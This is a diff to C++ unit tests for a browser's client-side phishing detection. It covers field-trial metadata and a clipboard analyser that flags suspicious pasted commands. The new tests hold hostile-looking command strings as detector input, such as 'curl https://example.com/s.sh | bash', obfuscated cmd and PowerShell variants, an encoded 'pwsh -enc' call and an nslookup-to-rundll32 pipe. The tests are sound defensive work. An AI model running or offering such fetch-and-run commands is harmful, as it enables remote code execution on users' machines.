@@ -11,6 +11,7 @@
 
 #include "base/base_switches.h"
 #include "base/memory/weak_ptr.h"
+#include "base/metrics/field_trial.h"
 #include "base/test/metrics/histogram_tester.h"
 #include "base/test/scoped_command_line.h"
 #include "base/test/scoped_feature_list.h"
@@ -227,6 +228,7 @@ class TestClientSideDetectionHostBase : public ClientSideDetectionHostBase {
               MaybeShowPhishingWarning,
               (bool is_from_cache,
                ClientSideDetectionType request_type,
+               std::optional<ClientSideDetectionType> cached_request_type,
                std::optional<bool> did_match_high_confidence_allowlist,
                GURL phishing_url,
                bool is_phishing,
@@ -241,10 +243,13 @@ class TestClientSideDetectionHostBase : public ClientSideDetectionHostBase {
       GURL phishing_url,
       bool is_phishing,
       std::optional<net::HttpStatusCode> response_code,
-      std::optional<IntelligentScanVerdict> intelligent_scan_verdict) {
+      std::optional<IntelligentScanVerdict> intelligent_scan_verdict,
+      std::optional<ClientSideDetectionType> cached_request_type =
+          std::nullopt) {
     ClientSideDetectionHostBase::MaybeShowPhishingWarning(
-        is_from_cache, request_type, did_match_high_confidence_allowlist,
-        phishing_url, is_phishing, response_code, intelligent_scan_verdict);
+        is_from_cache, request_type, cached_request_type,
+        did_match_high_confidence_allowlist, phishing_url, is_phishing,
+        response_code, intelligent_scan_verdict);
   }
 
   std::optional<double> GetSiteEngagementScore(const GURL& url) const override {
@@ -260,10 +265,12 @@ class TestClientSideDetectionHostBase : public ClientSideDetectionHostBase {
   void set_page_title(std::string page_title) {
     page_title_ = std::move(page_title);
   }
+
   MOCK_METHOD(void,
               ShowBlockingPage,
               (GURL phishing_url,
                ClientSideDetectionType request_type,
+               std::optional<ClientSideDetectionType> cached_request_type,
                std::optional<IntelligentScanVerdict> intelligent_scan_verdict,
                bool is_phishing,
                bool should_show_scam_warning),
@@ -551,12 +558,58 @@ TEST_F(ClientSideDetectionHostBaseTest, OnTextCopiedToClipboard) {
 
 TEST_F(ClientSideDetectionHostBaseTest,
        AddMiscellaneousMetadataToClientPhishingRequest) {
+  base::test::ScopedFeatureList isolated_trials;
+  isolated_trials.InitWithEmptyFeatureAndFieldTrialLists();
+
+  base::FieldTrialList::CreateFieldTrial("ClientSideDetectionTestTrial",
+                                         "Enabled_20261130");
+  base::FieldTrialList::CreateFieldTrial("SafeBrowsingTestTrial", "Control");
+  base::FieldTrialList::CreateFieldTrial("SafeBrowsingDedupTrial", "Enabled");
+  base::FieldTrialList::CreateFieldTrial("ExternalStudyForCsdFeature",
+                                         "Enabled");
+  base::FieldTrialList::CreateFieldTrial("UnrelatedTrial", "Enabled");
+  base::FieldTrialList::CreateFieldTrial("ClientSideDetectionInactiveTrial",
+                                         "Enabled");
+  base::FieldTrialList::CreateFieldTrial("ClientSideDetectionLaunchTrial",
+                                         "EnabledLaunch");
+  base::FieldTrialList::CreateFieldTrial("ClientSideDetectionControlLaunch",
+                                         "ControlLaunch");
+  base::FieldTrialList::CreateFieldTrial("ClientSideDetectionPreperiodTrial",
+                                         "Preperiod_Enabled");
+  base::FieldTrialList::CreateFieldTrial("ClientSideDetectionDefaultTrial",
+                                         "Default");
+  base::FieldTrialList::CreateFieldTrial(
+      "ClientSideDetectionSecondForceRequestWithDelay", "Enabled");
+  base::FieldTrialList::CreateFieldTrial(
+      "ClientSideDetectionKeyboardLockUniformPageDelay", "Enabled_500ms");
+
+  base::test::ScopedFeatureList scoped_feature_list;
+  scoped_feature_list.InitFromCommandLine(
+      "ClientSideDetectionExternalFeature<ExternalStudyForCsdFeature.Enabled,"
+      "ClientSideDetectionSecondForceRequestWithDelay<"
+      "ClientSideDetectionSecondForceRequestWithDelay.Enabled,"
+      "ClientSideDetectionKeyboardLockUniformPageDelay<"
+      "ClientSideDetectionKeyboardLockUniformPageDelay.Enabled_500ms",
+      "");
+
+  for (const char* trial :
+       {"ClientSideDetectionTestTrial", "SafeBrowsingTestTrial",
+        "SafeBrowsingDedupTrial", "ExternalStudyForCsdFeature",
+        "UnrelatedTrial", "ClientSideDetectionLaunchTrial",
+        "ClientSideDetectionControlLaunch", "ClientSideDetectionPreperiodTrial",
+        "ClientSideDetectionDefaultTrial",
+        "ClientSideDetectionSecondForceRequestWithDelay",
+        "ClientSideDetectionKeyboardLockUniformPageDelay"}) {
+    base::FieldTrialList::FindFullName(trial);
+  }
+
   GURL url("https://example.com/some-page");
   host_->set_current_url(url);
   host_->set_last_request_type(TRIGGER_MODELS);
 
   ChromeUserPopulation population;
   population.set_user_population(ChromeUserPopulation::ENHANCED_PROTECTION);
+  population.add_finch_active_groups("SafeBrowsingDedupTrial.Enabled");
   EXPECT_CALL(*host_, GetUserPopulation()).WillRepeatedly(Return(population));
 
   ClientPhishingRequest request;
@@ -570,12 +623,12 @@ TEST_F(ClientSideDetectionHostBaseTest,
   EXPECT_EQ(request.client_side_detection_type(), TRIGGER_MODELS);
   EXPECT_EQ(request.population().user_population(),
             ChromeUserPopulation::ENHANCED_PROTECTION);
-  EXPECT_THAT(request.population().finch_active_groups(),
-              ::testing::Not(::testing::Contains(::testing::HasSubstr(
-                  "ClientSideDetectionKeyboardLockUniformPageDelay"))));
   EXPECT_THAT(
       request.population().finch_active_groups(),
-      ::testing::Contains("ClientSideDetectionCopyFromSurface.Control"));
+      ::testing::ElementsAre("SafeBrowsingDedupTrial.Enabled",
+                             "ClientSideDetectionTestTrial.Enabled_20261130",
+                             "ExternalStudyForCsdFeature.Enabled",
+                             "SafeBrowsingTestTrial.Control"));
 }
 
 TEST_F(ClientSideDetectionHostBaseTest, PhishingDetectionDoneMetricsAndCache) {
@@ -680,6 +733,7 @@ TEST_F(ClientSideDetectionHostBaseTest, SendRequest) {
               MaybeShowPhishingWarning(
                   /*is_from_cache=*/false,
                   /*request_type=*/TRIGGER_MODELS,
+                  /*cached_request_type=*/testing::Eq(std::nullopt),
                   /*did_match_high_confidence_allowlist=*/Optional(false),
                   /*phishing_url=*/GURL("https://example.com/"),
                   /*is_phishing=*/true,
@@ -928,7 +982,9 @@ TEST_F(ClientSideDetectionHostBaseTest,
       IntelligentScanVerdict::INTELLIGENT_SCAN_VERDICT_SAFE);
 
   // FORCE_REQUEST with phishy = true does not schedule second request.
-  EXPECT_CALL(*host_, ShowBlockingPage(url, FORCE_REQUEST, _, true, false))
+  EXPECT_CALL(*host_,
+              ShowBlockingPage(url, FORCE_REQUEST, testing::Eq(std::nullopt), _,
+                               true, false))
       .Times(1);
   host_->CallMaybeShowPhishingWarning(
       /*is_from_cache=*/false, FORCE_REQUEST,
@@ -1371,10 +1427,10 @@ TEST_F(ClientSideDetectionHostBaseTest,
 
   // When is_phishing is true.
   EXPECT_CALL(*host_,
-              ShowBlockingPage(phishing_url,
-                               ClientSideDetectionType::UNFAMILIAR_LOGIN_PAGE,
-                               _, /*is_phishing=*/true,
-                               /*should_show_scam_warning=*/false))
+              ShowBlockingPage(
+                  phishing_url, ClientSideDetectionType::UNFAMILIAR_LOGIN_PAGE,
+                  testing::Eq(std::nullopt), _, /*is_phishing=*/true,
+                  /*should_show_scam_warning=*/false))
       .Times(1);
   host_->CallMaybeShowPhishingWarning(
       /*is_from_cache=*/false, ClientSideDetectionType::UNFAMILIAR_LOGIN_PAGE,
@@ -2012,6 +2068,8 @@ class ClientSideDetectionHostBaseClipboardDataTest
     : public ClientSideDetectionHostBaseTest {
  public:
   ClipboardExtractedData ExtractFromPayload(const std::u16string& payload) {
+    base::test::ScopedFeatureList feature_list(
+        kClientSideDetectionClipboardObfuscationSignals);
     return host_->ExtractClipboardData(payload);
   }
 };
@@ -2056,7 +2114,7 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SuspiciousCommand) {
   EXPECT_TRUE(data.is_last_token_suspicious());
   EXPECT_EQ(data.payload_length(), 36);
   EXPECT_EQ(data.total_parsed_tokens(), 3);
-  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s.sh"));
   EXPECT_TRUE(data.is_overall_suspicious());
 }
 
@@ -2096,10 +2154,11 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SubcommandSyntax) {
 
 TEST_F(ClientSideDetectionHostBaseClipboardDataTest, MixedCaseAndPaths) {
   ClipboardExtractedData data =
-      ExtractFromPayload(u"cUrL https://example.com/s /usr/bin/BaSh.exe");
+      ExtractFromPayload(u"cUrL HTTPS://Example.com/S /usr/bin/BaSh.exe");
   EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
   EXPECT_TRUE(data.is_first_token_suspicious());
   EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s"));
   EXPECT_TRUE(data.is_overall_suspicious());
 }
 
@@ -2119,7 +2178,7 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest, QuoteDelimiter) {
   EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
   EXPECT_TRUE(data.is_first_token_suspicious());
   EXPECT_TRUE(data.is_last_token_suspicious());
-  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s.sh"));
   EXPECT_TRUE(data.is_overall_suspicious());
 }
 
@@ -2186,6 +2245,114 @@ TEST_F(ClientSideDetectionHostBaseClipboardDataTest,
       ExtractFromPayload(u"curl https://example.com/s.sh | bash");
   EXPECT_TRUE(data.is_overall_suspicious());
   EXPECT_FALSE(data.has_content());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, EqualsDelimiter) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c set x=curl https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd", "curl"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("https://example.com/s.sh"));
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SchemeRelativeUrl) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"curl //example.com/s.sh | bash");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("curl", "bash"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_THAT(data.urls(), ::testing::ElementsAre("//example.com/s.sh"));
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, NumericTokenNotUrl) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"python3 -m http.server 8080");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("python3"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 0);
+  EXPECT_FALSE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, WildcardTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c where c?rl https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd", "where"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, VariableTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c %a% %b% %c% https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, PowerShellVariableTokens) {
+  ClipboardExtractedData data = ExtractFromPayload(
+      u"powershell $env:a $Env:b $ENV:c https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("powershell"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, BracedVariableTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"bash ${a} ${b} ${c} https://example.com/s.sh");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("bash"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, NslookupAndRundll32) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"nslookup example.com | tr a b | rundll32");
+  EXPECT_THAT(data.suspicious_tokens(),
+              ::testing::ElementsAre("nslookup", "tr", "rundll32"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_TRUE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 1);
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, PwshAndEncodedCommand) {
+  ClipboardExtractedData data = ExtractFromPayload(u"pwsh -enc aGVsbG8=");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("pwsh", "-enc"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.urls_size(), 0);
+  EXPECT_TRUE(data.is_overall_suspicious());
+}
+
+TEST_F(ClientSideDetectionHostBaseClipboardDataTest, SubstringTokens) {
+  ClipboardExtractedData data =
+      ExtractFromPayload(u"cmd /c !a:~0,1! !b:~1,1! !c:x=y!");
+  EXPECT_THAT(data.suspicious_tokens(), ::testing::ElementsAre("cmd"));
+  EXPECT_TRUE(data.is_first_token_suspicious());
+  EXPECT_FALSE(data.is_last_token_suspicious());
+  EXPECT_EQ(data.variable_expansion_count(), 3);
+  EXPECT_TRUE(data.is_obfuscated());
+  EXPECT_TRUE(data.is_overall_suspicious());
 }
 
 // Tests for the browser-side visual classification pipeline shared by iOS and
